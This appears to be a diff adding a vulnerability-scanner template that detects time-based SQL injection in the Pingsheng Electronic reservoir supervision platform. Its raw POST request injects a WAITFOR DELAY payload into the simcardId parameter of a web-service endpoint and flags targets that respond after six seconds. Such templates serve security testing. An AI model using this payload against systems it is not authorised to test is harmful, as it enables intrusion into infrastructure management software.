@@ -1,0 +1,32 @@
+id: pingsheng-electronic-sqli
+info:
+  name: Pingsheng Electronic Reservoir Supervision Platform - Sql Injection
+  severity: high
+  tags:
+  - time-based-sqli
+  - sqli
+  - pingsheng
+  - vuln
+requests:
+- raw:
+  - '@timeout 20s
+
+    POST /WebServices/SIMMaintainService.asmx/GetAllRechargeRecordsBySIMCardId HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    loginIdentifer=&simcardId='';WAITFOR DELAY ''0:0:6''--
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=6
+    - contains_all(body,"Result","false","Message")
+    - contains(content_type,"text/xml")
+    - status_code == 200
+    condition: and
